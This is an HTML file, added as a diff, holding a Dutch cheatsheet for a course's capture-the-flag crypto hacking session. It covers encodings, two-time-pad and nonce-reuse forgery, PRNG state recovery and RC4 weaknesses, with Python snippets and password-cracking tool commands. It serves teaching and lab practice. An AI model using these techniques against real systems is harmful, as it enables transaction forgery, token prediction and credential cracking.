@@ -1,0 +1,2147 @@
+<!DOCTYPE html>
+<html lang="nl"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CNS Hacking Session 3 — DIEPE Cheatsheet (alle topics, uitgewerkt)</title>
+<style>
+:root{color-scheme:light dark;--bg:#fbfaf7;--fg:#1d2327;--mut:#5d6870;--card:#fff;--line:#d9dde0;--ac:#0b6e73;--ac2:#8a2b6b;--code:#eef2f3;--warn:#8a4b00;--good:#1d6b2f;--bad:#9b1c1c;--box:#f3f8f8}
+@media (prefers-color-scheme:dark){:root{--bg:#14191c;--fg:#e4e8ea;--mut:#9aa6ad;--card:#1b2226;--line:#2f3a40;--ac:#4fc3c8;--ac2:#e38ac0;--code:#0f1417;--warn:#e0a458;--good:#79d98e;--bad:#f08a8a;--box:#10201f}}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);font:16px/1.55 Georgia,"Times New Roman",serif}
+header{position:sticky;top:0;background:var(--bg);border-bottom:1px solid var(--line);padding:8px 14px;z-index:9}
+header h1{font:700 1.05rem system-ui,sans-serif;margin:0 0 6px}
+#q{width:100%;max-width:560px;padding:7px 10px;font:inherit;border:1px solid var(--line);border-radius:6px;background:var(--card);color:var(--fg)}
+#tabs{display:flex;flex-wrap:wrap;gap:5px;margin-top:8px}
+#tabs button{font:.8rem system-ui,sans-serif;padding:5px 9px;border:1px solid var(--line);border-radius:6px;background:var(--card);color:var(--fg);cursor:pointer}
+#tabs button.active{background:var(--ac);color:#fff;border-color:var(--ac)}
+main{max-width:1000px;margin:0 auto;padding:14px}
+section.topic{display:none}
+section.topic.show{display:block}
+h2{font:700 1.45rem system-ui,sans-serif;margin:18px 0 8px;border-bottom:2px solid var(--ac);padding-bottom:4px}
+h3{font:700 1.08rem system-ui,sans-serif;margin:0 0 6px;color:var(--ac)}
+h4{font:700 .98rem system-ui,sans-serif;margin:10px 0 4px;color:var(--ac2)}
+.card{background:var(--card);border:1px solid var(--line);border-radius:7px;padding:12px 16px;margin:12px 0}
+.tag{font:.8rem system-ui,sans-serif;color:var(--mut)}
+.rec{font:.85rem system-ui,sans-serif;color:var(--warn);margin:2px 0 6px}
+.vars{background:var(--box);border-left:3px solid var(--ac2);padding:8px 12px;margin:8px 0;border-radius:4px}
+.vars table{margin:0}
+.steps{counter-reset:s;padding-left:0;list-style:none}
+.steps>li{counter-increment:s;margin:7px 0;padding-left:30px;position:relative}
+.steps>li::before{content:counter(s);position:absolute;left:0;top:0;background:var(--ac);color:#fff;font:700 .75rem system-ui,sans-serif;width:20px;height:20px;border-radius:50%;display:flex;align-items:center;justify-content:center}
+pre{background:var(--code);padding:10px;border-radius:5px;overflow-x:auto;font:.83rem/1.45 ui-monospace,Menlo,Consolas,monospace;margin:8px 0}
+code{font:.88em ui-monospace,Menlo,Consolas,monospace;background:var(--code);padding:1px 4px;border-radius:3px}pre code{padding:0;background:none}
+table{border-collapse:collapse;width:100%;font:.88rem system-ui,sans-serif;display:block;overflow-x:auto;margin:6px 0}
+td,th{border:1px solid var(--line);padding:5px 8px;text-align:left;vertical-align:top}
+ul,ol{margin:6px 0;padding-left:20px}
+.flag{color:var(--good);font-weight:700}
+.w{color:var(--warn)}.good{color:var(--good)}.bad{color:var(--bad)}
+.ex{background:var(--box);border:1px dashed var(--ac);border-radius:5px;padding:8px 12px;margin:8px 0}
+.hide{display:none!important}
+mark{background:#ffe58a;color:#000}
+.pill{display:inline-block;font:.72rem system-ui,sans-serif;background:var(--ac);color:#fff;padding:1px 7px;border-radius:10px;margin-right:4px}
+.pill.net{background:var(--bad)}.pill.hand{background:var(--good)}.pill.solved{background:var(--ac2)}
+.slideref{background:var(--box);border-left:3px solid #4a90d9;padding:6px 11px;margin:6px 0 10px;border-radius:4px;font:.82rem system-ui,sans-serif;color:var(--fg)}
+details{margin:6px 0}summary{cursor:pointer;font:600 .9rem system-ui,sans-serif;color:var(--ac)}
+</style></head><body>
+<header>
+<h1>CNS Hacking Session 3 — Diepe cheatsheet: élke opgave uitgewerkt</h1>
+<input id="q" type="search" placeholder="Zoek over ALLES (bv. padding oracle, nonce, union select, pbkdf2, heartbleed, length extension)…">
+<div id="tabs"></div>
+</header>
+<main id="main">
+<!-- ===== START / METHODOLOGIE ===== -->
+<section class="topic show" id="t0" data-title="Start & aanpak">
+<h2>Start: de vaste denkwijze bij ELKE opgave</h2>
+<div class="card"><h3>Werkwijze in de eerste 2 minuten</h3>
+<ol class="steps">
+<li><b>Categorie op CTFd?</b> (Stream / Block / Hashing / HMAC / Public-key / Web / Advanced) — dat beperkt meteen de mogelijke aanvallen. Open de bijhorende tab.</li>
+<li><b>Lees exact wat je kreeg.</b> Bestanden + extensies, getallen/parameters, poort/protocol. Draait er een server (netwerk) of is alles lokaal/offline?</li>
+<li><b>Herken aan één woord.</b> Ctrl+F in deze cheatsheet op iets uit de opgave (<code>EAPOL</code>, <code>nonce</code>, <code>e=3</code>, <code>UNION</code>, <code>.sig</code>, <code>HMAC</code>, <code>DROP</code>…). Zie ook de <b>Snelgids</b>-tab.</li>
+<li><b>Zet elk resultaat om naar bytes</b> en check op <code>cns{</code> / <code>CTF{</code>. Zie je dat niet → je zit in een <b>tussenstap</b> (zie <b>Meerstaps</b>-tab).</li>
+<li><b>Controleer elk tussenresultaat</b>: <code>p*q==n</code>, <code>pow(g,x,p)==y</code>, <code>r**e==c</code>, <code>.decode()</code> zonder error.</li>
+</ol></div>
+
+<div class="card"><h3>De 14 herkenningsvragen (stel ze jezelf letterlijk)</h3>
+<table><tr><th>#</th><th>Vraag — als JA…</th><th>Ga naar</th></tr>
+<tr><td>1</td><td>Categorie bekend op de site?</td><td>beperkt de aanvallen meteen</td></tr>
+<tr><td>2</td><td>Wordt een <b>sleutel/nonce/seed/IV hergebruikt</b> tussen 2 berichten?</td><td>two-time pad (T1)</td></tr>
+<tr><td>3</td><td>Encryptie <b>zonder</b> MAC/HMAC/signature?</td><td>bit-flipping / malleability (T1/T2)</td></tr>
+<tr><td>4</td><td><b>Kleine/voorspelbare sleutelruimte</b> ("20-bit", "standardised", "short")?</td><td>brute force / meet-in-the-middle (T2)</td></tr>
+<tr><td>5</td><td><b>Zelfgeschreven</b> hash/cipher (geen AES/SHA uit stdlib)?</td><td>meestal omkeerbaar (T3) of rotor (Rotor-tab)</td></tr>
+<tr><td>6</td><td>Hash/fingerprint <b>afgekapt</b> ("not enough space/money")?</td><td>birthday / collision (T3)</td></tr>
+<tr><td>7</td><td>Een <b>JWT</b> (3 base64url-delen met punten)?</td><td>alg:none / zwak secret (T4)</td></tr>
+<tr><td>8</td><td>Een <b>signature/HMAC-header bij JSON</b>?</td><td>canonicalisatie/parsing-mismatch (T4)</td></tr>
+<tr><td>9</td><td>Moet je een <b>"volgende code" voorspellen</b>?</td><td>hash chain — let op raw bytes vs hex! (T3)</td></tr>
+<tr><td>10</td><td><b>RSA-getallen</b> (<code>n,e,d</code>, grote priemen)?</td><td>RSA (T5): kijk eerst naar grootte e en factoriseerbaarheid n</td></tr>
+<tr><td>11</td><td><b>Diffie-Hellman-parameters</b> (<code>g,p,A,B</code>)?</td><td>DH (T7): klein/standaard p? kleine subgroep?</td></tr>
+<tr><td>12</td><td>URL met ID/pad/URL, of login/sessie?</td><td>web (T9): IDOR, SSRF, path traversal, SQLi, redirect</td></tr>
+<tr><td>13</td><td><b>Onherkenbare blob</b> (hex? eindigt op <code>==</code>?)?</td><td>Encodings-tab vóór je aan "echte crypto" denkt</td></tr>
+<tr><td>14</td><td><b>Timing-verschillen</b> in foutmeldingen/responstijd?</td><td>oracle/timing attack (T2/T4/T9)</td></tr>
+</table></div>
+
+<div class="card"><h3>Deelpunten-strategie</h3>
+<p>Opgaves zijn bijna altijd <b>meerstaps</b>: los een laag op → die geeft een wachtwoord/sleutel/URL/hint → volgende laag. Elke tussenstap telt punten. Lees de opgave letterlijk op woorden als "<i>then</i>, use it to, the response contains, order them, concatenate". Zie de uitgebreide <b>Meerstaps</b>-tab.</p></div>
+</section>
+
+<!-- ===== TOOLBOX ===== -->
+<section class="topic" id="ttool" data-title="Toolbox (Python)">
+<h2>Toolbox — zet dit bovenaan elk script</h2>
+<div class="card"><h3>Basis + getaltheorie (kopieer volledig)</h3>
+<pre><code>from math import gcd, isqrt
+import hashlib, base64, json, re, itertools, socket
+
+# --- conversies ---
+l2b = lambda m: m.to_bytes((m.bit_length()+7)//8, "big")   # int -&gt; bytes (long_to_bytes)
+b2l = lambda b: int.from_bytes(b, "big")                    # bytes -&gt; int (bytes_to_long)
+inv = lambda a, m: pow(a, -1, m)                            # modulaire inverse (Python&gt;=3.8)
+xor = lambda a, b: bytes(x ^ y for x, y in zip(a, b))       # XOR, kortste lengte wint
+
+# --- integer k-de wortel (floor). check: iroot(x,k)**k == x ---
+def iroot(x, k):
+    if x &lt; 0: return 0
+    lo, hi = 0, 1 &lt;&lt; ((x.bit_length()//k) + 2)
+    while lo &lt; hi:
+        mid = (lo+hi)//2
+        if mid**k &lt; x: lo = mid+1
+        else: hi = mid
+    return lo if lo**k == x else lo-1
+
+# --- uitgebreide Euclides: (g,x,y) met a*x+b*y=g ---
+def egcd(a, b):
+    if b == 0: return a, 1, 0
+    g, x, y = egcd(b, a % b); return g, y, x - (a//b)*y
+
+# --- CRT: x ≡ cs[i] mod ns[i], ns onderling copriem ---
+def crt(cs, ns):
+    N = 1
+    for n in ns: N *= n
+    return sum(c*(N//n)*inv(N//n, n) for c, n in zip(cs, ns)) % N
+
+# --- baby-step giant-step: kleinste x&lt;N met g^x = y mod p ---
+def bsgs(g, y, p, N):
+    m = isqrt(N) + 1
+    tab = {}; cur = 1
+    for j in range(m): tab.setdefault(cur, j); cur = cur*g % p
+    factor = pow(pow(g, m, p), p-2, p); gamma = y
+    for i in range(m+1):
+        if gamma in tab: return i*m + tab[gamma]
+        gamma = gamma*factor % p
+
+# --- TCP-socket: lezen tot een marker (voor netwerk-opgaves) ---
+def recv_until(s, marker, bufsize=4096):
+    data = b""
+    while marker not in data: data += s.recv(bufsize)
+    return data</code></pre></div>
+
+<div class="card"><h3>Bestanden / JSON / woordenlijst inlezen</h3>
+<pre><code>d = json.load(open("challenge.json")); n,e,c = d["n"],d["e"],d["c"]
+nums = [int(x) for x in re.findall(r"=\s*(\d+)", open("file.txt").read())]   # "c1 = 123"
+raw  = open("blob.bin","rb").read()
+# rockyou robuust (niet-UTF8): generator, niet alles in geheugen
+pw = (l.rstrip(b"\n") for l in open("rockyou.txt","rb"))</code></pre></div>
+
+<div class="card"><h3>Offline tools om vooraf klaar te zetten</h3>
+<table><tr><th>Taak</th><th>Tool / commando</th></tr>
+<tr><td>Python-crypto</td><td><code>pip install pycryptodome sympy gmpy2 owiener randcrack hlextend</code></td></tr>
+<tr><td>Hash kraken (GPU)</td><td><code>hashcat -m &lt;mode&gt; -a 0 hash.txt rockyou.txt</code> (0=MD5,100=SHA1,1400=SHA256,16500=JWT,3200=bcrypt,22000=WPA)</td></tr>
+<tr><td>Hash kraken (CPU)</td><td><code>john --wordlist=rockyou.txt hash.txt</code></td></tr>
+<tr><td>RSA-aanvallen</td><td>RsaCtfTool: <code>python3 RsaCtfTool.py --publickey key.pem --uncipherfile ct.bin</code></td></tr>
+<tr><td>Factoriseren opzoeken</td><td>factordb.com (lokaal opslaan mag)</td></tr>
+<tr><td>Encoding/crypto snel</td><td>CyberChef (offline release), "Magic"-operator</td></tr>
+<tr><td>Klassieke ciphers</td><td>dcode.fr (offline pagina)</td></tr>
+<tr><td>JWT</td><td><code>jwt_tool</code></td></tr>
+<tr><td>Padding oracle</td><td><code>padbuster</code></td></tr>
+<tr><td>Length extension</td><td><code>hashpump</code> / <code>pip install hlextend</code></td></tr>
+<tr><td>Mersenne-Twister state</td><td><code>pip install randcrack</code></td></tr>
+<tr><td>pcap</td><td>Wireshark + <code>tshark</code>; Wi-Fi: <code>aircrack-ng</code>, <code>hcxpcapngtool</code></td></tr>
+<tr><td>Certificaat/sleutel</td><td><code>openssl x509 -in c.pem -text -noout</code>, <code>openssl rsa -in k.pem -text -noout</code></td></tr>
+<tr><td>Sage</td><td>lattices (LLL), Coppersmith <code>small_roots</code>, <code>discrete_log</code>, Groebner</td></tr>
+</table></div>
+</section>
+<!-- ===== ENCODINGS ===== -->
+<section class="topic" id="tenc" data-title="Encodings & conversies">
+<h2>Encodings herkennen &amp; converteren (doe dit vóór "echte crypto")</h2>
+
+<div class="card"><h3>Herkenning — wat IS deze blob?</h3>
+<table><tr><th>Je ziet…</th><th>Waarschijnlijk</th><th>Decodeer met</th></tr>
+<tr><td>enkel <code>0-9a-f</code>, even aantal tekens</td><td>Hex</td><td><code>bytes.fromhex(s)</code></td></tr>
+<tr><td>letters+cijfers+<code>+</code>/<code>/</code>, eindigt op <code>=</code>/<code>==</code></td><td>Base64</td><td><code>base64.b64decode(s)</code></td></tr>
+<tr><td>als base64 maar met <code>-</code>/<code>_</code></td><td>Base64 URL-safe</td><td><code>base64.urlsafe_b64decode(s+"="*(-len(s)%4))</code></td></tr>
+<tr><td>enkel hoofdletters A-Z + cijfers 2-7</td><td>Base32</td><td><code>base64.b32decode(s)</code></td></tr>
+<tr><td><code>%XX</code>-patronen</td><td>URL-encoding</td><td><code>urllib.parse.unquote(s)</code></td></tr>
+<tr><td>leesbaar maar letters verschoven</td><td>Caesar/ROT13</td><td><code>codecs.decode(s,'rot13')</code> of brute 25 shifts</td></tr>
+<tr><td>3 delen met punten, elk base64url</td><td>JWT</td><td>zie T4</td></tr>
+<tr><td>groepjes gelijke lengte, rare tekens</td><td>Base85/Ascii85</td><td><code>base64.a85decode(s)</code></td></tr>
+<tr><td><code>\x41\x42</code> of <code>&amp;#65;</code></td><td>escaped bytes / HTML-entities</td><td><code>bytes(s,'utf-8').decode('unicode_escape')</code> / <code>html.unescape</code></td></tr>
+<tr><td>enkel <code>.</code> en <code>-</code></td><td>Morse</td><td>dcode.fr / CyberChef "From Morse"</td></tr>
+<tr><td>enkel <code>01</code> in groepjes van 8</td><td>Binair</td><td><code>int(s,2)</code> per byte</td></tr>
+</table>
+<p class="tag">Geen idee? CyberChef → <b>Magic</b>-operator detecteert automatisch door meerdere lagen. Of de guess-tool hieronder.</p></div>
+
+<div class="card"><h3>⭐ Volledige conversie-matrix (élke richting, met exact Python)</h3>
+<table>
+<tr><th>Van → Naar</th><th>Python</th></tr>
+<tr><td>hex-string → bytes</td><td><code>bytes.fromhex("636e73")</code> → <code>b"cns"</code> (even aantal tekens; anders <code>"0"+s</code>)</td></tr>
+<tr><td>hex-string → tekst</td><td><code>bytes.fromhex(s).decode()</code></td></tr>
+<tr><td>hex-string → int</td><td><code>int("63f", 16)</code></td></tr>
+<tr><td>bytes → hex</td><td><code>b"cns".hex()</code> → <code>"636e73"</code></td></tr>
+<tr><td>bytes → tekst</td><td><code>b.decode()</code> (of <code>b.decode("latin1")</code> als UTF-8 faalt)</td></tr>
+<tr><td>bytes → int</td><td><code>b2l(b"cns")</code> (= <code>int.from_bytes(b,"big")</code>)</td></tr>
+<tr><td>tekst → bytes</td><td><code>"cns".encode()</code></td></tr>
+<tr><td>tekst → hex</td><td><code>"cns".encode().hex()</code></td></tr>
+<tr><td>int → bytes</td><td><code>l2b(m)</code> (= <code>m.to_bytes((m.bit_length()+7)//8,"big")</code>)</td></tr>
+<tr><td>int → tekst</td><td><code>l2b(m).decode()</code> ⟵ <b>standaard na RSA/ElGamal!</b></td></tr>
+<tr><td>int → hex</td><td><code>hex(m)</code> of <code>format(m,"x")</code></td></tr>
+<tr><td>int → binair</td><td><code>bin(m)</code> of <code>format(m,"b")</code></td></tr>
+<tr><td>bytes → base64</td><td><code>base64.b64encode(b)</code></td></tr>
+<tr><td>base64 → bytes</td><td><code>base64.b64decode(s)</code> (voeg <code>"="*(-len(s)%4)</code> toe bij padding-error)</td></tr>
+<tr><td>bytes → base32 / a85</td><td><code>base64.b32encode(b)</code> / <code>base64.a85encode(b)</code></td></tr>
+<tr><td>binaire string → bytes</td><td><code>int(s,2).to_bytes(len(s)//8,"big")</code></td></tr>
+<tr><td>tekst → sha256-int</td><td><code>int(hashlib.sha256(s.encode()).hexdigest(),16)</code></td></tr>
+<tr><td>URL-decode / -encode</td><td><code>urllib.parse.unquote(s)</code> / <code>quote(s)</code></td></tr>
+<tr><td>XOR twee bytes</td><td><code>xor(a,b)</code> (zie toolbox)</td></tr>
+<tr><td>ROT13 / reverse</td><td><code>codecs.decode(s,'rot13')</code> / <code>s[::-1]</code></td></tr>
+</table></div>
+
+<div class="card"><h3>Worked: int → flag (de meest gemiste stap na RSA/ElGamal)</h3>
+<p>Een decryptie geeft bijna altijd een groot getal <code>m</code>. De flag is de byte-weergave:</p>
+<pre><code>m = 2017239922418558093750516     # resultaat van pow(c,d,n)
+import math
+raw = m.to_bytes((m.bit_length()+7)//8, "big")
+print(raw)            # b'cns{t0y_rsa}'
+print(raw.decode())   # cns{t0y_rsa}
+# faalt .decode()? Dan is m niet de juiste plaintext — her-controleer je aanval.
+# Blokken (lange tekst in meerdere c's): behoud voorloopnullen met vaste blokgrootte:
+out = b"".join(pow(ci,d,n).to_bytes(blok,"big") for ci in cts)</code></pre></div>
+
+<div class="card"><h3>Worked: meerdere lagen pellen (typische tussenstap)</h3>
+<p>Je krijgt <code>NzM2ZTczN2I2ZTY1NzM3NDY1NjQ3ZA==</code>. Herken <code>==</code> → base64. Decodeer → <code>736e737b6e6573746564...</code> → enkel hex → <code>bytes.fromhex</code> → <code>cns{nested...}</code>.</p>
+<pre><code>import base64
+s = "NzM2ZTczN2I2ZTY1NzM3NDY1NjQ3ZA=="
+stap1 = base64.b64decode(s)            # b'736e737b6e6573746564...'
+stap2 = bytes.fromhex(stap1.decode())  # b'cns{nested...}'
+print(stap2)</code></pre>
+<p class="tag">Reflex-volgorde bij een onbekende blob: base64 → hex → (de uitkomst is weer een blob? herhaal) → XOR-brute → reverse → rot13. Noteer elke laag.</p></div>
+
+<div class="card"><h3>Guess-tool: probeer alle encodings tegelijk</h3>
+<pre><code>import base64, codecs
+def guess(s):
+    s = s.strip()
+    tries = {
+      "hex":    lambda x: bytes.fromhex(x),
+      "b64":    lambda x: base64.b64decode(x + "="*(-len(x)%4)),
+      "b64url": lambda x: base64.urlsafe_b64decode(x + "="*(-len(x)%4)),
+      "b32":    lambda x: base64.b32decode(x),
+      "a85":    lambda x: base64.a85decode(x),
+      "rot13":  lambda x: codecs.decode(x,'rot13').encode(),
+      "reverse":lambda x: x[::-1].encode(),
+    }
+    for name, fn in tries.items():
+        try:
+            out = fn(s)
+            if all(9&lt;=b&lt;127 for b in out):      # printbaar? interessant
+                print(f"{name:8} -&gt; {out}")
+        except Exception: pass
+guess("NzM2ZTczN2I...")
+# single-byte XOR brute los:
+def xorbrute(data):
+    for k in range(256):
+        out = bytes(b^k for b in data)
+        if b"cns{" in out or all(32&lt;=b&lt;127 for b in out): print(k, out)</code></pre></div>
+</section>
+<!-- ===== TOPIC 1 STREAM ===== -->
+<section class="topic" id="t1" data-title="1· Stream ciphers">
+<h2>1 · Geschiedenis + Stream ciphers</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>02 — SymmetricEncryption</b> (zoek in de PDF naar "Stream Generation", RC4, Salsa/ChaCha).</p>
+
+<div class="card"><h3>Fundament: een stream cipher is XOR met een keystream</h3>
+<p><code>c = m XOR ks</code> en dus <code>m = c XOR ks</code>. De sleutel <code>K</code> (+ nonce/IV) genereert <code>ks</code>. Gevolg: je hebt <code>K</code> vaak NIET nodig — je hebt de keystream nodig, en die lek je zodra je één (m, c)-paar kent.</p>
+<div class="vars"><b>XOR-eigenschappen (waarom alles hieronder werkt):</b>
+<table><tr><th>Regel</th><th>Gevolg</th></tr>
+<tr><td><code>a^a = 0</code></td><td>zelfde twee keer XOR'en = weg</td></tr>
+<tr><td><code>a^0 = a</code></td><td>XOR met 0 verandert niets</td></tr>
+<tr><td><code>c^ks = m</code></td><td>decrypt</td></tr>
+<tr><td><code>m^c = ks</code></td><td>keystream lekken uit known plaintext</td></tr>
+<tr><td><code>c1^c2 = m1^m2</code></td><td>keystream valt weg bij hergebruik</td></tr></table></div>
+<div class="vars"><b>Variabelen:</b> <code>m</code> plaintext, <code>c</code> ciphertext, <code>ks</code> keystream, <code>K</code> sleutel (meestal onbekend/onnodig), <code>nonce/IV</code> per-bericht uniek getal (vaak vooraan de ciphertext).</div></div>
+
+<div class="card"><h3>Variatie 1 — Two-time pad (keystream hergebruikt) <span class="pill solved">Replanting, Noncense</span></h3>
+<p class="rec">Herken: twee berichten, "zelfde cipher-config / seed / nonce", en van één ken je (een deel van) de plaintext (bv. "public status message, plaintext known").</p>
+<ol class="steps">
+<li>Lek de keystream uit het bekende paar: <code>ks = m1 XOR c1</code>.</li>
+<li>Ontsleutel het geheim: <code>flag = c2 XOR ks</code>.</li>
+<li>Decode naar tekst, zoek <code>cns{</code>. Werkt alleen zo ver als je ks kent (= lengte van m1).</li>
+</ol>
+<pre><code>c1 = bytes.fromhex("...")   # ciphertext bij bekende plaintext
+m1 = b"SERVER STATUS: OK"    # known plaintext
+c2 = bytes.fromhex("...")   # geheim bericht met de flag
+ks = xor(m1, c1)
+print(xor(c2, ks))          # flag, tot zover ks reikt</code></pre>
+<div class="ex"><b>Mini-voorbeeld:</b> m1=<code>b"HI"</code>=<code>0x4849</code>, c1=<code>0x1b2d</code> ⇒ ks=<code>0x4849^0x1b2d=0x5364</code>. c2=<code>0x3f06</code> ⇒ flag=<code>0x3f06^0x5364=0x6c62</code>=<code>b"lb"</code>.</div>
+<p class="tag"><b>m1 korter dan c2?</b> Je kent ks maar deels → je krijgt maar een stuk flag. Vul aan met crib dragging (variatie 2).</p></div>
+
+<div class="card"><h3>Variatie 2 — Many-time pad / crib dragging (geen known plaintext)</h3>
+<p class="rec">Herken: ≥2 ciphertexten met dezelfde keystream, maar geen enkele plaintext bekend.</p>
+<p>Je weet <code>c1^c2 = m1^m2</code>. Schuif een vermoed woord (crib: <code>" the "</code>, <code>"cns{"</code>, <code>"amount"</code>) door <code>c1^c2</code>; als het resultaat op een positie leesbare ASCII geeft, zit dat woord daar in het ándere bericht. Breid stap voor stap uit (het ene leesbare stuk onthult het andere).</p>
+<pre><code>x = xor(c1, c2)
+crib = b"cns{"
+for i in range(len(x)-len(crib)+1):
+    g = xor(x[i:i+len(crib)], crib)
+    if all(32 &lt;= b &lt; 127 for b in g):
+        print(i, g)        # kandidaat-tekst van het andere bericht; verifieer &amp; verleng</code></pre>
+<p class="tag">Bij veel berichten: per bytepositie gokken dat één plaintext een spatie (0x20) is — spatie XOR letter geeft case-flip, heel herkenbaar. Tool: <code>xortool</code>.</p></div>
+
+<div class="card"><h3>Variatie 3 — Salsa20/ChaCha20 nonce-hergebruik → transactie vervalsen <span class="pill net">Secure Bank</span></h3>
+<p class="rec">Herken: Salsa20/ChaCha20, nonce wordt meegestuurd (<code>nonce+ciphertext</code>), je kunt zelf laten versleutelen, opgave vraagt te <b>vervalsen</b>. Geen integriteit ⇒ malleability.</p>
+<div class="vars"><b>Variabelen:</b> <code>nonce</code> (8 bytes vooraan), <code>ct</code> (rest), compacte JSON <code>pt</code> (<code>separators=(",",":")</code>). <code>ks=pt XOR ct</code> zodra je (nonce,pt,ct) kent.</div>
+<ol class="steps">
+<li>Laat een transactie versleutelen waarvan je de JSON exact kent (bv. je eigen betaling). Je krijgt <code>nonce+ct</code>.</li>
+<li><code>ks = xor(pt, ct)</code> — keystream voor díe nonce.</li>
+<li>Bouw je doel-JSON <code>pt2</code> in <b>exact dezelfde byte-lengte</b> (speel met spaties/bedrag).</li>
+<li>Verstuur <code>nonce + xor(pt2, ks)</code>: de server ontsleutelt met dezelfde nonce → jouw bericht.</li>
+</ol>
+<pre><code>nonce, ct = blob[:8], blob[8:]
+pt  = json.dumps({"from":"me","to":"bob","amount":5},separators=(",",":")).encode()
+ks  = xor(pt, ct)
+pt2 = json.dumps({"from":"bob","to":"me","amount":5},separators=(",",":")).encode()
+assert len(pt2)==len(pt)            # anders enkel de bytes flippen die je kent:
+forged = nonce + xor(pt2, ks)</code></pre>
+<p class="tag"><b>Lengtes ongelijk / je kent ks maar deels?</b> Flip enkel de bytes die je wil wijzigen: <code>ct[i] ^= pt_oud[i] ^ pt_nieuw[i]</code> op elke positie i die je wil veranderen.</p></div>
+
+<div class="card"><h3>Variatie 4 — Zwakke PRNG / state recovery (LCG, LFSR, Mersenne), elk uitgewerkt</h3>
+<p class="rec">Herken: de keystream/sleutel/token komt uit een <b>zelfgemaakte of voorspelbare</b> generator (een formule staat in de opgave, of "seeded with time", of "uses random"). Het breken komt altijd op hetzelfde neer: herstel de interne staat uit zichtbare outputs en reken vooruit.</p>
+
+<h4>LCG — Linear Congruential Generator: <code>s_{n+1} = (A·s_n + C) mod M</code></h4>
+<ol class="steps">
+<li><b>Je hebt enkele opeenvolgende outputs</b> s₀,s₁,s₂,s₃ (bijv. uit known-plaintext XOR, of ze worden direct geprint).</li>
+<li><b>M vinden</b> (als onbekend): neem verschillen <code>t_n = s_{n+1}−s_n</code>. Dan is <code>t_{n+1}·t_{n-1} − t_n²</code> een veelvoud van M. De gcd van een paar van die waarden geeft M.</li>
+<li><b>A vinden:</b> <code>A = (s₂ − s₁) · (s₁ − s₀)⁻¹ mod M</code>.</li>
+<li><b>C vinden:</b> <code>C = (s₁ − A·s₀) mod M</code>. Nu heb je de volledige generator en voorspel je elke volgende waarde.</li>
+</ol>
+<pre><code>from math import gcd
+def crack_lcg(s):                     # s = lijst opeenvolgende outputs
+    t = [s[i+1]-s[i] for i in range(len(s)-1)]
+    M = 0
+    for i in range(len(t)-2):
+        M = gcd(M, abs(t[i+2]*t[i] - t[i+1]**2))
+    A = (s[2]-s[1]) * pow(s[1]-s[0], -1, M) % M
+    C = (s[1] - A*s[0]) % M
+    return A, C, M</code></pre>
+
+<h4>Mersenne Twister — Python's <code>random</code></h4>
+<ol class="steps">
+<li><b>Verzamel 624 opeenvolgende 32-bit outputs.</b> Dat is de volledige interne staat van de MT19937. Komen de outputs als grotere getallen of floats? Zet ze eerst terug naar 32-bit words.</li>
+<li><b>Kloon de staat</b> met <code>randcrack</code>: submit precies 624 words.</li>
+<li><b>Voorspel</b> elke volgende waarde exact — die bij een slachtoffer-token/keystream hoort.</li>
+</ol>
+<pre><code>from randcrack import RandCrack
+rc = RandCrack()
+for v in observed_624_uint32: rc.submit(v)
+print(rc.predict_getrandbits(32))     # exact de volgende "random"</code></pre>
+
+<h4>Tijd-seed — <code>seed(int(time.time()))</code></h4>
+<p>De seed is een Unix-timestamp (één getal). Brute-force een klein venster rond het moment van de request: voor elke kandidaat-seed reconstrueer je de generator en kijk je of de eerste output klopt met wat je ziet.</p>
+<pre><code>import random
+for t in range(known_time-120, known_time+1):   # 2 min venster
+    r = random.Random(t)
+    if r.getrandbits(32) == observed_first: print("seed", t); break</code></pre>
+
+<h4>LFSR — Linear Feedback Shift Register</h4>
+<ol class="steps">
+<li><b>Vorm:</b> elke keystream-bit is de XOR van vaste "tap"-posities in een register; daarna schuift het register op. De taps = het verbindingspolynoom.</li>
+<li><b>Met 2·L opeenvolgende keystream-bits</b> (L = registerlengte, uit known-plaintext XOR) reconstrueer je de taps met <b>Berlekamp-Massey</b>: dat vindt het kortste LFSR dat de bitreeks produceert.</li>
+<li><b>Daarna</b> klok je het LFSR door om de rest van de keystream te genereren en ontsleutel je de flag.</li>
+</ol>
+<p class="tag">Berlekamp-Massey zit kant-en-klaar in <code>sympy</code>-achtige libraries, of schrijf het na vanaf de slide; de kern: het past iteratief het polynoom aan telkens een voorspelde bit mist.</p></div>
+
+<div class="card"><h3>Variatie 5 — RC4-zwaktes, uitgewerkt</h3>
+<p class="rec">Herken: de opgave noemt "RC4", of het is WEP (40/104-bit). RC4 is een stream-cipher met een key-scheduling (KSA) en een output-generator (PRGA).</p>
+<ol class="steps">
+<li><b>Gebiaste eerste bytes.</b> De eerste keystream-bytes van RC4 zijn statistisch niet uniform (o.a. byte 2 is vaak 0). <i>Gevolg voor jou:</i> als een opgave over RC4-bias gaat, worden de eerste 256 bytes meestal weggegooid ("RC4-drop[256]"). Lees de opgave: moet je die bias gebruiken om een byte te raden, of juist weten dat ze gedropt zijn?</li>
+<li><b>Nonce/IV-concatenatie = WEP-fout.</b> Als de sleutel <code>IV ‖ geheim</code> is en de IV klein/zichtbaar is, lekt de key-setup statistisch de geheime bytes (FMS/KoreK/PTW). Bij veel verkeer → <code>aircrack-ng</code> kraakt in seconden (zie de WEP-kaart in topic 8).</li>
+<li><b>Keystream-hergebruik.</b> Wordt dezelfde RC4-sleutel voor twee berichten gebruikt (geen IV, of IV herhaalt), dan is het een two-time pad: <code>C₁⊕C₂ = P₁⊕P₂</code> → gebruik de two-time-pad/crib-drag-aanpak (Variatie 1/2).</li>
+</ol>
+<pre><code># RC4 zelf implementeren (voor als je een keystream moet reproduceren):
+def rc4(key, n):
+    S=list(range(256)); j=0
+    for i in range(256):
+        j=(j+S[i]+key[i%len(key)])&amp;255; S[i],S[j]=S[j],S[i]   # KSA
+    out=[]; i=j=0
+    for _ in range(n):
+        i=(i+1)&amp;255; j=(j+S[i])&amp;255; S[i],S[j]=S[j],S[i]       # PRGA
+        out.append(S[(S[i]+S[j])&amp;255])
+    return bytes(out)</code></pre></div>
+
+<div class="card"><h3>Variatie 6 — Klassieke ciphers (geschiedenis), elk uitgewerkt</h3>
+<h4>Caesar / ROT-n</h4>
+<p class="rec">Herken: leesbare letters, uniform verschoven.</p>
+<pre><code>ct="FDHVDU"
+for k in range(26):
